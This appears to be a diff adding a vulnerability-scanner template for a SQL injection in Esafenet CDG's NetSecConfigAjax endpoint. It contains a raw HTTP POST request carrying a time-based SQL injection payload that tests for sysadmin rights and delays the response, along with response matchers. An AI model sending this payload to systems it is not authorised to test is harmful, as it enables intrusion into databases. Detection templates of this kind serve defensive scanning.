@@ -1,0 +1,28 @@
+id: esafenet-netsecconfigajax-sqli
+info:
+  name: Esafenet CDG NetSecConfigAjax - Sql Injection
+  severity: high
+  tags:
+  - esafenet
+  - sqli
+  - vuln
+requests:
+- raw:
+  - 'POST /CDGServer3/NetSecConfigAjax;Service HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    command=updateNetSec&state=123'';if (select IS_SRVROLEMEMBER(''sysadmin''))=1 WAITFOR DELAY ''0:0:5''--
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(content_type,"text/html")
+    - "contains(body,\"\u64CD\u4F5C\u6210\u529F\")"
+    - status_code == 200
+    condition: and
